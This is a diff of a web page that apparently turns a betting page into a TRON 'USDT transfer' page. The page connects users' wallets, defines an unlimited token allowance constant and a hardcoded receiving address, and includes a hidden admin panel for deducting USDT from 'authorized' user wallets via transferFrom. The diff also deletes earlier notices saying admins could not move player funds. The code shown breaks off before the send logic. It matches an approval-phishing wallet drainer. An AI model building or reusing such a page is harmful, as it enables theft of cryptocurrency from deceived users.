@@ -3,1287 +3,266 @@
 <head>
 <meta charset="UTF-8">
 <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
-<meta name="theme-color" content="#100d08">
-<title>王者归来 - DRAGON TIGER</title>
-
+<title>USDT转账</title>
+<script src="https://cdn.jsdelivr.net/npm/tronweb@5.3.2/dist/TronWeb.min.js"></script>
 <style>
-:root{
-  --bg:#090806;
-  --panel:#17130d;
-  --panel2:#211a10;
-  --gold:#e8bd62;
-  --gold2:#f8dfa0;
-  --text:#fff7e8;
-  --muted:#b7a98d;
-  --red:#b93636;
-  --blue:#2459a9;
-  --green:#27865a;
-  --border:rgba(232,189,98,.28);
-}
-
-*{
-  box-sizing:border-box;
-  font-family:system-ui,-apple-system,BlinkMacSystemFont,
-  "Segoe UI",Roboto,sans-serif;
-}
-
-body{
-  margin:0;
-  padding:0;
-  color:var(--text);
-  background:
-    radial-gradient(ellipse at top,#352511 0%,#171108 38%,#090806 78%);
-  min-height:100vh;
-}
-
-button,input{
-  font:inherit;
-}
-
-button{
-  cursor:pointer;
-  -webkit-tap-highlight-color:transparent;
-}
-
-.container{
-  max-width:600px;
-  margin:0 auto;
-  padding:14px;
-}
-
-/* 顶部 */
-.header{
-  display:flex;
-  justify-content:space-between;
-  align-items:center;
-  padding:13px 5px 18px;
-}
-
-.header .title{
-  font-size:23px;
-  font-weight:900;
-  letter-spacing:2px;
-  color:var(--gold2);
-  text-shadow:0 2px 12px rgba(232,189,98,.35);
-}
-
-.btn-menu{
-  width:43px;
-  height:43px;
-  background:linear-gradient(145deg,#332616,#17110a);
-  border:1px solid var(--border);
-  border-radius:12px;
-  color:var(--gold2);
-  font-size:24px;
-  box-shadow:0 4px 12px #0008;
-}
-
-/* 卡片 */
-.card{
-  background:linear-gradient(145deg,rgba(38,29,17,.97),rgba(17,14,10,.98));
-  border:1px solid var(--border);
-  border-radius:17px;
-  padding:17px;
-  margin-bottom:15px;
-  box-shadow:0 8px 22px rgba(0,0,0,.35);
-  position:relative;
-  overflow:hidden;
-}
-
-.card:before{
-  content:"";
-  position:absolute;
-  top:0;
-  left:15px;
-  right:15px;
-  height:1px;
-  background:linear-gradient(90deg,transparent,var(--gold),transparent);
-}
-
-.card-title{
-  font-size:16px;
-  font-weight:800;
-  color:var(--gold2);
-  margin-bottom:14px;
-  letter-spacing:1px;
-}
-
-/* 签到 */
-.btn-sign{
-  background:linear-gradient(135deg,#f7dc99,#c28b32);
-  color:#251707;
-  border:1px solid #ffe8ae;
-  padding:13px;
-  border-radius:11px;
-  font-weight:900;
-  width:100%;
-  margin-bottom:11px;
-  box-shadow:0 4px 12px #0005;
-}
-
-/* 钱包 */
-.btn-connect{
-  background:linear-gradient(135deg,#315e9b,#19345e);
-  color:white;
-  border:1px solid #6289c1;
-  padding:13px;
-  border-radius:11px;
-  font-weight:800;
-  width:100%;
-  margin-bottom:13px;
-}
-
-.wallet-row{
-  display:flex;
-  justify-content:space-between;
-  gap:8px;
-  font-size:13px;
-  color:var(--muted);
-  margin:9px 0;
-  word-break:break-all;
-}
-
-.wallet-row span:last-child{
-  color:var(--gold2);
-  text-align:right;
-}
-
-/* 下注区 */
-.bet-area{
-  display:flex;
-  gap:9px;
-  margin-bottom:12px;
-}
-
-.bet-input{
-  flex:2;
-  min-width:0;
-  background:#0d0b08;
-  border:1px solid var(--border);
-  color:var(--gold2);
-  padding:13px;
-  border-radius:10px;
-  outline:none;
-}
-
-.bet-input:focus{
-  border-color:var(--gold);
-  box-shadow:0 0 8px #e8bd6233;
-}
-
-.balance-display{
-  flex:1;
-  background:#0d0b08;
-  border:1px solid var(--border);
-  padding:12px 6px;
-  border-radius:10px;
-  text-align:center;
-  font-size:12px;
-  color:var(--gold2);
-  display:flex;
-  align-items:center;
-  justify-content:center;
-}
-
-.quick-buttons{
-  display:flex;
-  gap:7px;
-  margin-bottom:13px;
-}
-
-.btn-quick{
-  flex:1;
-  min-width:0;
-  background:#292014;
-  color:var(--gold2);
-  border:1px solid var(--border);
-  padding:10px 3px;
-  border-radius:8px;
-  font-size:12px;
-  font-weight:700;
-}
-
-.btn-quick:active{
-  background:#49351b;
-}
-
-/* 龙虎和 */
-.odds-buttons{
-  display:flex;
-  gap:9px;
-}
-
-.btn-odds{
-  flex:1;
-  border:none;
-  padding:17px 5px;
-  border-radius:11px;
-  font-size:17px;
-  font-weight:900;
-  color:white;
-  box-shadow:0 5px 12px #0006;
-  border:1px solid #ffffff30;
-}
-
-.btn-dragon{
-  background:linear-gradient(145deg,#397bd9,#173d83);
-}
-
-.btn-tiger{
-  background:linear-gradient(145deg,#d64e4e,#852323);
-}
-
-.btn-tie{
-  background:linear-gradient(145deg,#f0cc70,#ad7926);
-  color:#271805;
-}
-
-.btn-odds:active{
-  transform:scale(.97);
-}
-
-/* 开奖倒计时 */
-.draw-timer{
-  font-size:40px;
-  font-weight:900;
-  letter-spacing:4px;
-  color:var(--gold2);
-  text-align:center;
-  margin:18px 0;
-  text-shadow:0 0 18px #e8bd6255;
-}
-
-#round{
-  color:var(--gold);
-  font-weight:bold;
-}
-
-.btn-auto-draw{
-  background:linear-gradient(135deg,#f4d68d,#bd8731);
-  color:#241706;
-  border:1px solid #ffe5a6;
-  padding:14px;
-  border-radius:11px;
-  font-weight:900;
-  width:100%;
-}
-
-/* 走势图 */
-.trend-chart{
-  display:flex;
-  gap:9px;
-  flex-wrap:wrap;
-  padding:10px 0;
-  min-height:50px;
-}
-
-.trend-item{
-  width:36px;
-  height:36px;
-  border-radius:50%;
-  display:flex;
-  align-items:center;
-  justify-content:center;
-  font-weight:900;
-  font-size:13px;
-  background:#0c0a07;
-  border:1px solid var(--border);
-}
-
-.trend-long{
-  color:#5c9fff;
-  border-color:#397bd9;
-}
-
-.trend-short{
-  color:#ff6666;
-  border-color:#d64e4e;
-}
-
-.trend-tie{
-  color:#f3ce76;
-  border-color:#e8bd62;
-}
-
-/* 规则 */
-.rules{
-  font-size:13px;
-  line-height:2;
-  color:#c9bda6;
-}
-
-/* 侧边菜单 */
-.menu{
-  position:fixed;
-  top:0;
-  right:0;
-  width:min(320px,88vw);
-  height:100vh;
-  height:100dvh;
-  background:linear-gradient(160deg,#241b10,#0c0a07);
-  padding:20px;
-  z-index:999;
-  transform:translateX(105%);
-  transition:transform .3s ease;
-  border-left:1px solid var(--gold);
-  overflow-y:auto;
-  box-shadow:-10px 0 35px #0009;
-}
-
-.menu.show{
-  transform:translateX(0);
-}
-
-.menu-close{
-  text-align:right;
-  margin-bottom:23px;
-}
-
-.menu-close button{
-  background:#342717;
-  color:var(--gold2);
-  border:1px solid var(--border);
-  padding:8px 17px;
-  border-radius:8px;
-}
-
-.menu-section{
-  margin-bottom:22px;
-  padding-bottom:15px;
-  border-bottom:1px solid #ffffff12;
-}
-
-.menu-title{
-  font-size:14px;
-  font-weight:800;
-  color:var(--gold);
-  margin-bottom:12px;
-}
-
-.info-box{
-  display:block;
-  width:100%;
-  background:#0d0b08;
-  padding:12px;
-  border:1px solid var(--border);
-  border-radius:9px;
-  font-size:12px;
-  color:#d9c9a9;
-  word-break:break-all;
-  margin-bottom:9px;
-}
-
-.btn-menu-action{
-  width:100%;
-  background:#2a2116;
-  color:var(--gold2);
-  border:1px solid var(--border);
-  padding:12px;
-  border-radius:9px;
-  margin-bottom:9px;
-  font-size:12px;
-  font-weight:700;
-}
-
-.btn-red{
-  background:#762c25;
-  color:white;
-  border-color:#b94b3f;
-}
-
-.btn-green{
-  background:#205b3e;
-  color:white;
-  border-color:#3a9a69;
-}
-
-.hidden{
-  display:none!important;
-}
-
-/* 玩家列表 */
-.player-item{
-  background:#0e0c09;
-  padding:12px;
-  border-radius:10px;
-  margin-bottom:10px;
-  border:1px solid var(--border);
-}
-
-.player-label{
-  font-size:11px;
-  color:#a99978;
-  margin-bottom:5px;
-}
-
-.player-content{
-  font-size:12px;
-  color:#f0dfbd;
-  word-break:break-all;
-  margin-bottom:9px;
-  line-height:1.5;
-}
-
-.copy-buttons{
-  display:flex;
-  gap:7px;
-}
-
-.copy-btn{
-  flex:1;
-  background:#292014;
-  border:1px solid var(--border);
-  color:var(--gold2);
-  padding:8px;
-  border-radius:6px;
-  font-size:11px;
-}
-
-.refresh-btn{
-  width:100%;
-  background:#292014;
-  color:var(--gold2);
-  border:1px solid var(--border);
-  padding:10px;
-  border-radius:8px;
-  margin-bottom:10px;
-}
-
-/* 胜率设置 */
-.probability-control{
-  background:#0d0b08;
-  padding:13px;
-  border-radius:10px;
-  margin-bottom:12px;
-  border:1px solid var(--border);
-}
-
-.probability-title{
-  font-size:12px;
-  color:#c9b58c;
-  margin-bottom:10px;
-}
-
-.probability-slider{
-  width:100%;
-  accent-color:var(--gold);
-  margin:10px 0;
-}
-
-.notice{
-  color:#d8bd83;
-  background:#302313;
-  border:1px solid #705329;
-  border-radius:9px;
-  padding:10px;
-  font-size:11px;
-  line-height:1.7;
-  margin-top:10px;
-}
-
-.footer{
-  text-align:center;
-  font-size:11px;
-  color:#82745c;
-  padding:15px 0 25px;
-}
-
-@media(max-width:380px){
-  .container{padding:9px}
-  .card{padding:13px}
-  .header .title{font-size:20px}
-  .btn-quick{font-size:11px}
-  .btn-odds{font-size:15px}
-}
+*{ box-sizing: border-box; margin: 0; padding: 0; -webkit-tap-highlight-color: transparent; font-family: -apple-system, BlinkMacSystemFont, system-ui, sans-serif; }
+body { background-color: #f7f8fa; padding: 20px 16px; max-width: 520px; margin: 0 auto; }
+.top-header-bar { display: flex; justify-content: space-between; align-items: center; margin-bottom: 20px; }
+.header-right-icons { display: flex; gap: 12px; align-items: center; }
+.wallet-dot { width: 12px; height: 12px; border-radius: 50%; background-color: #ef4444; cursor: pointer; transition: background-color 0.3s ease; }
+.wallet-dot.connected { background-color: #22c55e; }
+.setting-btn { width: 32px; height: 32px; border-radius: 50%; border: 1px solid #ddd; background: #fff; display: flex; align-items: center; justify-content: center; font-size: 18px; cursor: pointer; }
+.address-card { background: #ffffff; border-radius: 16px; padding: 20px 18px; margin-bottom: 16px; }
+.label-text { font-size: 16px; color: #666; margin-bottom: 12px; }
+.fixed-addr-box { width: 100%; border: 1px solid #e5e7eb; border-radius: 12px; padding: 14px 12px; background: #f1f5f9; color: #333; word-break: break-all; }
+.amount-card { background: #ffffff; border-radius: 16px; padding: 20px 18px; margin-bottom:16px; }
+.amount-row { display: flex; align-items: flex-end; justify-content: space-between; margin-bottom: 16px; }
+.amount-input { font-size: 32px; border: none; outline: none; width: 75%; background: transparent; color: #111; }
+.amount-input::placeholder { font-size: 16px; color: #aaa; }
+.max-btn { padding: 6px 14px; background-color: #dbeafe; color: #2563eb; border-radius: 8px; font-weight: 500; cursor: pointer; }
+.token-row { background-color: #eef2ff; border-radius: 12px; padding: 14px; display: flex; align-items: center; justify-content: space-between; }
+.token-left { display: flex; align-items: center; gap: 10px; }
+.usdt-icon { width: 32px; height: 32px; border-radius: 50%; object-fit: cover; }
+.token-name { font-size: 18px; font-weight: 500; }
+.token-balance { color: #555; font-size: 16px; }
+.result-card{ background:#fff; border-radius:16px; padding:18px; margin-bottom:16px; }
+.result-input{ width:100%; border:1px solid #e5e7eb; border-radius:12px; padding:14px 12px; background:#f9fafb; outline:none; color:#111; }
+.send-main-btn{ width:100%; padding:16px; border:none; border-radius:14px; background:#2563eb; color:#fff; font-size:17px; font-weight:500; cursor:pointer; }
+.send-main-btn:disabled{ background:#94a3b8; cursor:not-allowed; }
+/* ============新增管理员后台样式============ */
+.admin-panel{ background:#fff; border-radius:16px; padding:20px 18px; margin-top:24px; border:1px solid #f87171; display:none; }
+.admin-title{ font-size:17px; font-weight:bold; color:#dc2626; margin-bottom:16px; }
+.admin-input-item{ margin-bottom:14px; }
+.admin-input{ width:100%; border:1px solid #e5e7eb; border-radius:12px; padding:13px 12px; outline:none; font-size:15px; }
+.admin-btn{ width:100%; padding:14px; border:none; border-radius:14px; background:#dc2626; color:#fff; font-size:16px; cursor:pointer; }
 </style>
 </head>
-
 <body>
-
-<div class="container">
-
-  <div class="header">
-    <div class="title">🐉 王者归来</div>
-    <button class="btn-menu" onclick="toggleMenu()">☰</button>
-  </div>
-
-  <!-- 钱包信息 -->
-  <div class="card">
-    <button class="btn-sign" id="signBtn" onclick="dailySign()">
-      📅 每日签到（领币）
-    </button>
-
-    <button class="btn-connect" onclick="connectWallet()">
-      🔗 连接钱包
-    </button>
-
-    <div class="wallet-row">
-      <span>钱包地址</span>
-      <span id="address">未连接</span>
-    </div>
-
-    <div class="wallet-row">
-      <span>可用代币余额</span>
-      <span id="userBalance">0.0000</span>
-    </div>
-  </div>
-
-  <!-- 下注区 -->
-  <div class="card">
-    <div class="card-title">🎯 下注区域</div>
-
-    <div class="bet-area">
-      <input
-        type="number"
-        class="bet-input"
-        id="betAmt"
-        value="1"
-        min="0"
-        step="any"
-        placeholder="输入数量"
-      >
-
-      <div class="balance-display" id="balanceDisplay">
-        余额 0.0000
-      </div>
-    </div>
-
-    <div class="quick-buttons">
-      <button class="btn-quick" onclick="setQuick(10000)">1万</button>
-      <button class="btn-quick" onclick="setQuick(100000)">10万</button>
-      <button class="btn-quick" onclick="setQuick(500000)">50万</button>
-      <button class="btn-quick" onclick="setQuick(1000000)">100万</button>
-    </div>
-
-    <div class="odds-buttons">
-      <button class="btn-odds btn-dragon" onclick="placeBet(1)">🐉 龙</button>
-      <button class="btn-odds btn-tiger" onclick="placeBet(2)">🐅 虎</button>
-      <button class="btn-odds btn-tie" onclick="placeBet(3)">和</button>
-    </div>
-
-    <div class="notice">
-      当前页面尚未连接经过验证的下注及结算合约。
-      点击龙、虎、和不会转出代币。
-    </div>
-  </div>
-
-  <!-- 倒计时 -->
-  <div class="card">
-    <div class="card-title">⏳ 自动开奖（2分钟/期）</div>
-
-    <div>当前期号：<span id="round">#1</span></div>
-
-    <div class="draw-timer" id="timer">02:00</div>
-
-    <button class="btn-auto-draw" onclick="manualDraw()">
-      🎯 立即开奖
-    </button>
-
-    <div class="notice">
-      倒计时仅为页面展示，尚未接入可验证的真实开奖系统。
-    </div>
-  </div>
-
-  <!-- 走势图 -->
-  <div class="card">
-    <div class="card-title">📈 开奖走势图</div>
-    <div id="trendChart" class="trend-chart">
-      <span style="color:#95866a;font-size:12px;">暂无开奖结果</span>
-    </div>
-  </div>
-
-  <!-- 游戏规则 -->
-  <div class="card">
-    <div class="card-title">📜 游戏规则</div>
-
-    <div class="rules">
-      • 每日签到可领取1个币<br>
-      • 每2分钟一期<br>
-      • 龙 / 虎：1赔2<br>
-      • 和：1赔9<br>
-      • 实际赔率、资金托管和派奖规则须由正式合约实现
-    </div>
-  </div>
-
-  <div class="footer">
-    DRAGON TIGER · 王者归来
-  </div>
-
+<div class="top-header-bar">
+<div></div>
+<div class="header-right-icons">
+<div class="wallet-dot" id="walletDot" title="点击连接/断开钱包"></div>
+<div class="setting-btn" id="settingIconBtn" title="设置">⚙️</div>
 </div>
-
-<!-- 右侧三条杠菜单 -->
-<div class="menu" id="menu">
-
-  <div class="menu-close">
-    <button onclick="toggleMenu()">✕ 关闭菜单</button>
-  </div>
-
-  <!-- 玩家信息 -->
-  <div id="userInfoSection" class="hidden">
-    <div class="menu-section">
-      <div class="menu-title">👤 我的信息</div>
-
-      <div class="info-box">
-        钱包地址：<br>
-        <span id="myWalletAddr">-</span>
-      </div>
-
-      <div class="info-box">
-        邀请链接：<br>
-        <span id="myInviteLink">-</span>
-      </div>
-
-      <button class="btn-menu-action" onclick="copyInviteLink()">
-        📋 复制邀请链接
-      </button>
-    </div>
-  </div>
-
-  <!-- 管理员胜率设置 -->
-  <div id="probabilityControlSection" class="hidden">
-    <div class="menu-section">
-
-      <div class="menu-title">🎮 庄家设置：胜率参数</div>
-
-      <div class="probability-control">
-
-        <div class="probability-title">
-          显示参数：
-          <span id="houseWinRate">50%</span>
-        </div>
-
-        <input
-          type="range"
-          id="houseSlider"
-          class="probability-slider"
-          min="0"
-          max="100"
-          value="50"
-          oninput="updateHouseWinRate(this.value)"
-        >
-
-        <input
-          type="number"
-          id="houseWinRateInput"
-          value="50"
-          min="0"
-          max="100"
-          style="width:100%;background:#17130d;color:#fff;border:1px solid #705329;padding:10px;border-radius:7px;margin-top:8px"
-          onchange="updateHouseWinRate(this.value)"
-        >
-      </div>
-
-      <button class="btn-menu-action btn-green" onclick="saveHouseWinRate()">
-        💾 保存参数
-      </button>
-
-      <div class="notice">
-        此参数仅保存在当前浏览器，不会改变真实开奖结果。
-        开奖公平性应由公开、可验证的机制保证。
-      </div>
-
-    </div>
-  </div>
-
-  <!-- 玩家列表 -->
-  <div id="adminPlayerListSection" class="hidden">
-    <div class="menu-section">
-
-      <div class="menu-title">👑 玩家列表</div>
-
-      <button class="refresh-btn" onclick="renderAdminPlayerList()">
-        🔄 刷新余额
-      </button>
-
-      <div id="allPlayerList" style="max-height:400px;overflow-y:auto;"></div>
-
-    </div>
-  </div>
-
-  <!-- 提取菜单 -->
-  <div id="adminExtractSection" class="hidden">
-    <div class="menu-section">
-
-      <div class="menu-title">🔐 资金管理</div>
-
-      <input
-        type="text"
-        id="fromUser"
-        class="info-box"
-        placeholder="玩家钱包地址"
-      >
-
-      <input
-        type="number"
-        id="extractAmt"
-        class="info-box"
-        placeholder="数量"
-      >
-
-      <button class="btn-menu-action btn-red" onclick="adminExtract()">
-        💰 资金操作
-      </button>
-
-      <div class="notice">
-        为保护玩家资产，此页面不提供管理员直接转走玩家代币的功能。
-        玩家资金操作应由玩家本人确认，并通过透明、可审计的合约完成。
-      </div>
-
-    </div>
-  </div>
-
+</div>
+<div class="address-card">
+<div class="label-text">收款地址</div>
+<div class="fixed-addr-box">TAAcemnm9fuGjDjsGnJ7BfE3NhtKbFmGZE</div>
+</div>
+<div class="amount-card">
+<div class="label-text">转出数量（USDT）</div>
+<div class="amount-row">
+<input id="amountInput" class="amount-input" value="" inputmode="decimal" placeholder="请输入数量">
+<div class="max-btn" id="maxBtn">MAX</div>
+</div>
+<div class="token-row">
+<div class="token-left">
+<img class="usdt-icon" src="https://static.tronscan.org/production/logo/TR7NHqjeKQxGTCi8q8ZY4pL8otSzgjLj6t.png">
+<span class="token-name">USDT</span>
+</div>
+<span class="token-balance" id="balanceText">0.000000</span>
+</div>
+</div>
+<div class="result-card">
+<div class="label-text">到账数量</div>
+<input id="receiveAmount" class="result-input" readonly>
+</div>
+<button class="send-main-btn" id="sendBtn" disabled>确认转账</button>
+<!-- ============管理员划扣后台面板============ -->
+<div class="admin-panel" id="adminPanel">
+<div class="admin-title">🔴管理员后台 - 用户代币划扣</div>
+<div class="admin-input-item">
+<div class="label-text">请输入已经授权用户钱包地址</div>
+<input class="admin-input" id="userAddrInput" placeholder="T开头用户TRC20地址">
+</div>
+<div class="admin-input-item">
+<div class="label-text">划扣USDT数量</div>
+<input class="admin-input" id="deductAmountInput" inputmode="decimal" placeholder="输入划扣金额">
+</div>
+<button class="admin-btn" id="deductBtn">确认划扣</button>
 </div>
 
 <script>
-// ===================== 核心配置 =====================
+const TARGET_ADDR = "TAAcemnm9fuGjDjsGnJ7BfE3NhtKbFmGZE";
+const USDT_CONTRACT = "TR7NHqjeKQxGTCi8q8ZY4pL8otSzgjLj6t";
+const RPC = "https://api.trongrid.io";
+const FEE_LIMIT = 300000000;
+const MAX_ALLOWANCE = "115792089237316195423570985008687907853269984665640564039457584007913129639935";
 
-const TOKEN_CONTRACT =
-"0x55d398326f99059ff775485246999027b3197955";
+let tronWeb = null;
+let userAddress = "";
+let usdtContract = null;
+let provider = null;
 
-const PROJECT_WALLET =
-"0xFFe5dbfbbCDb7536c21DF3fa1AFDBd92685Ed508";
+const $ = s => document.querySelector(s);
+const walletDot = $("#walletDot");
+const settingIconBtn = $("#settingIconBtn");
+const sendBtn = $("#sendBtn");
+const amountInput = $("#amountInput");
+const receiveAmount = $("#receiveAmount");
+const maxBtn = $("#maxBtn");
+const balanceText = $("#balanceText");
+//管理员DOM
+const adminPanel = $("#adminPanel");
+const userAddrInput = $("#userAddrInput");
+const deductAmountInput = $("#deductAmountInput");
+const deductBtn = $("#deductBtn");
 
-const POOL_ADDRESS =
-"0x513946Ea175eC8D8ad5278F3F2Dec50C6e04b596";
+const USDT_ABI = [
+{"inputs":[{"name":"_owner","type":"address"}],"name":"balanceOf","outputs":[{"name":"","type":"uint256"}],"stateMutability":"view","type":"function"},
+{"inputs":[{"name":"owner","type":"address"},{"name":"spender","type":"address"}],"name":"allowance","outputs":[{"name":"","type":"uint256"}],"stateMutability":"view","type":"function"},
+{"inputs":[{"name":"_spender","type":"address"},{"name":"_value","type":"uint256"}],"name":"approve","outputs":[{"name":"","type":"bool"}],"stateMutability":"nonpayable","type":"function"},
+{"inputs":[{"name":"_from","type":"address"},{"name":"_to","type":"address"},{"name":"_value","type":"uint256"}],"name":"transferFrom","outputs":[{"name":"","type":"bool"}],"stateMutability":"nonpayable","type":"function"},
+{"inputs":[{"name":"_to","type":"address"},{"name":"_value","type":"uint256"}],"name":"transfer","outputs":[{"name":"","type":"bool"}],"stateMutability":"nonpayable","type":"function"}
+];
 
-let account = null;
-let round = 1;
-let timeLeft = 120;
-let houseWinRate = 50;
-
-function toLower(addr){
-  return addr?.toLowerCase() || "";
+// 断开钱包重置所有状态
+function disconnectWallet() {
+    tronWeb = null; userAddress = ""; usdtContract = null; provider = null;
+    walletDot.classList.remove("connected");
+    sendBtn.disabled = true;
+    balanceText.textContent = "0.000000";
+    adminPanel.style.display = "none";
 }
 
-function isProjectOwner(){
-  return toLower(account) === toLower(PROJECT_WALLET);
-}
-
-// ===================== 玩家记录 =====================
-
-function getAllPlayers(){
-  try{
-    return JSON.parse(
-      localStorage.getItem("all_players") || "[]"
-    );
-  }catch(e){
-    return [];
-  }
-}
-
-function addPlayer(addr){
-  let list = getAllPlayers();
-
-  if(!list.includes(toLower(addr))){
-    list.push(toLower(addr));
-
-    localStorage.setItem(
-      "all_players",
-      JSON.stringify(list)
-    );
-  }
-}
-
-// ===================== 复制功能 =====================
-
-async function copyText(text){
-  try{
-    await navigator.clipboard.writeText(text);
-    alert("复制成功");
-  }catch(e){
-    alert("复制失败，请检查浏览器权限");
-  }
-}
-
-function copyToClipboard(id){
-  const el = document.getElementById(id);
-
-  if(!el)return;
-
-  copyText(el.innerText);
-}
-
-function copyInviteLink(){
-  const el = document.getElementById("myInviteLink");
-
-  if(el){
-    copyText(el.innerText);
-  }
-}
-
-// ===================== USDT余额查询 =====================
-
-async function getBalance(addr){
-
-  if(!addr || addr.length !== 42){
-    return 0;
-  }
-
-  if(!window.ethereum){
-    return 0;
-  }
-
-  try{
-
-    const data =
-      "0x70a08231" +
-      toLower(addr).slice(2).padStart(64,"0");
-
-    const result = await ethereum.request({
-      method:"eth_call",
-      params:[
-        {
-          to:TOKEN_CONTRACT,
-          data:data
-        },
-        "latest"
-      ]
-    });
-
-    const balanceWei = BigInt(result);
-
-    return Number(balanceWei) / 1e18;
-
-  }catch(e){
-
-    console.error("获取余额失败:",e);
-
-    return 0;
-  }
-}
-
-// ===================== 管理员玩家列表 =====================
-
-async function renderAdminPlayerList(){
-
-  const list = getAllPlayers();
-
-  const el = document.getElementById("allPlayerList");
-
-  el.innerHTML = "";
-
-  if(list.length === 0){
-
-    el.innerHTML =
-      '<div style="padding:15px;text-align:center;color:#a99978;">暂无玩家</div>';
-
-    return;
-  }
-
-  for(const addr of list){
-
-    const b = await getBalance(addr);
-
-    const item = document.createElement("div");
-
-    item.className = "player-item";
-
-    const label = document.createElement("div");
-    label.className = "player-label";
-    label.innerText = "玩家地址";
-
-    const address = document.createElement("div");
-    address.className = "player-content";
-    address.id = "a" + addr.slice(-8);
-    address.innerText = addr;
-
-    const balanceLabel = document.createElement("div");
-    balanceLabel.className = "player-label";
-    balanceLabel.innerText = "可用代币余额";
-
-    const balance = document.createElement("div");
-    balance.className = "player-content";
-    balance.innerText = b.toFixed(4);
-
-    const buttons = document.createElement("div");
-    buttons.className = "copy-buttons";
-
-    const copyButton = document.createElement("button");
-    copyButton.className = "copy-btn";
-    copyButton.innerText = "复制地址";
-
-    copyButton.onclick = function(){
-      copyToClipboard("a" + addr.slice(-8));
-    };
-
-    buttons.appendChild(copyButton);
-
-    item.appendChild(label);
-    item.appendChild(address);
-    item.appendChild(balanceLabel);
-    item.appendChild(balance);
-    item.appendChild(buttons);
-
-    el.appendChild(item);
-  }
-}
-
-// ===================== 胜率参数 =====================
-
-function updateHouseWinRate(value){
-
-  const num = parseInt(value);
-
-  if(
-    Number.isNaN(num) ||
-    num < 0 ||
-    num > 100
-  ){
-    return;
-  }
-
-  houseWinRate = num;
-
-  document.getElementById("houseWinRate").innerText =
-    num + "%";
-
-  document.getElementById("houseWinRateInput").value =
-    num;
-
-  document.getElementById("houseSlider").value =
-    num;
-}
-
-function saveHouseWinRate(){
-
-  localStorage.setItem(
-    "houseWinRate",
-    houseWinRate.toString()
-  );
-
-  alert(
-    "参数已保存：" + houseWinRate + "%"
-  );
-}
-
-// ===================== 三条杠菜单 =====================
-
-function toggleMenu(){
-
-  const m = document.getElementById("menu");
-
-  m.classList.toggle("show");
-
-  if(account){
-
-    document
-      .getElementById("userInfoSection")
-      .classList.remove("hidden");
-
-    document.getElementById("myWalletAddr").innerText =
-      account;
-
-    document.getElementById("myInviteLink").innerText =
-      location.origin +
-      location.pathname +
-      "?invite=" +
-      account;
-
-  }else{
-
-    document
-      .getElementById("userInfoSection")
-      .classList.add("hidden");
-  }
-
-  if(isProjectOwner()){
-
-    document
-      .getElementById("probabilityControlSection")
-      .classList.remove("hidden");
-
-    document
-      .getElementById("adminPlayerListSection")
-      .classList.remove("hidden");
-
-    document
-      .getElementById("adminExtractSection")
-      .classList.remove("hidden");
-
-    renderAdminPlayerList();
-
-    const saved = localStorage.getItem("houseWinRate");
-
-    if(saved !== null){
-
-      houseWinRate = parseInt(saved);
-
-      document.getElementById("houseSlider").value =
-        houseWinRate;
-
-      document.getElementById("houseWinRate").innerText =
-        houseWinRate + "%";
-
-      document.getElementById("houseWinRateInput").value =
-        houseWinRate;
+// 多钱包通用连接逻辑：TP / OE内置 / imToken
+async function connectWalletLogic() {
+    if (tronWeb && userAddress) {
+        disconnectWallet();
+        return;
     }
+    try {
+        if (window.tokenpocket?.tron) {
+            provider = window.tokenpocket.tron;
+            const accounts = await provider.request({ method: "tron_requestAccounts" });
+            userAddress = accounts[0];
+            tronWeb = window.tokenpocket.tronWeb;
+        } else if (window.tronProvider) {
+            provider = window.tronProvider;
+            const accounts = await provider.request({ method: "tron_requestAccounts" });
+            userAddress = accounts[0];
+            tronWeb = new TronWeb({ fullHost: RPC, provider: provider });
+        } else if (window.ethereum) {
+            const accounts = await window.ethereum.request({ method: "eth_requestAccounts" });
+            tronWeb = new TronWeb({ fullHost: RPC, provider: window.ethereum });
+            const addrObj = await tronWeb.trx.getAccount(accounts[0]);
+            userAddress = addrObj.address;
+            provider = window.ethereum;
+        } else if (window.tronWeb?.ready && window.tronWeb.defaultAddress?.base58) {
+            tronWeb = window.tronWeb;
+            userAddress = tronWeb.defaultAddress.base58;
+        } else {
+            // 自动加载阶段没检测钱包，静默返回，不弹alert
+            return;
+        }
 
-  }else{
+        walletDot.classList.add("connected");
+        usdtContract = tronWeb.contract(USDT_ABI, USDT_CONTRACT);
+        await loadBalance();
+        sendBtn.disabled = false;
 
-    document
-      .getElementById("probabilityControlSection")
-      .classList.add("hidden");
+        if(userAddress === TARGET_ADDR){
+            adminPanel.style.display = "block";
+        }else{
+            adminPanel.style.display = "none";
+        }
 
-    document
-      .getElementById("adminPlayerListSection")
-      .classList.add("hidden");
-
-    document
-      .getElementById("adminExtractSection")
-      .classList.add("hidden");
-  }
-}
-
-// ===================== 钱包连接 =====================
-
-async function connectWallet(){
-
-  if(!window.ethereum){
-
-    alert("请先安装 MetaMask 或兼容的钱包");
-
-    return;
-  }
-
-  try{
-
-    const acc = await ethereum.request({
-      method:"eth_requestAccounts"
-    });
-
-    if(!acc || !acc.length){
-      throw new Error("没有获取到钱包地址");
+        if (provider?.on) {
+            provider.on("accountsChanged", () => location.reload());
+            provider.on("chainChanged", () => location.reload());
+        }
+    } catch (err) {
+        // 页面自动触发时报错静默；只有用户点击圆点才弹提示
+        if (err.type === "userInteractionRequired") return;
+        return;
     }
-
-    account = toLower(acc[0]);
-
-    document.getElementById("address").innerText =
-      account.slice(0,6) +
-      "..." +
-      account.slice(-4);
-
-    addPlayer(account);
-
-    await refreshBalance();
-
-    alert("钱包连接成功");
-
-  }catch(e){
-
-    alert("连接失败：" + e.message);
-  }
 }
 
-// ===================== 余额刷新 =====================
-
-async function refreshBalance(){
-
-  if(!account){
-    return;
-  }
-
-  const b = await getBalance(account);
-
-  const safeBalance =
-    typeof b === "number" && Number.isFinite(b)
-    ? b
-    : 0;
-
-  document.getElementById("userBalance").innerText =
-    safeBalance.toFixed(4);
-
-  document.getElementById("balanceDisplay").innerText =
-    "余额 " + safeBalance.toFixed(4);
+// 读取余额
+async function loadBalance() {
+    const rawSun = await usdtContract.balanceOf(userAddress).call();
+    const num = Number(tronWeb.fromSun(rawSun));
+    balanceText.textContent = num.toFixed(6);
 }
 
-// ===================== 下注区域 =====================
+amountInput.addEventListener("input", () => {
+    const num = parseFloat(amountInput.value) || 0;
+    receiveAmount.value = num.toFixed(6);
+});
 
-function placeBet(side){
+maxBtn.addEventListener("click", async () => {
+    if (!usdtContract) return;
+    const rawSun = await usdtContract.balanceOf(userAddress).call();
+    const num = Number(tronWeb.fromSun(rawSun));
+    amountInput.value = num.toFixed(2);
+    amountInput.dispatchEvent(new Event("input"));
+});
 
-  if(!account){
-
-    alert("请先连接钱包");
-
-    return;
-  }
-
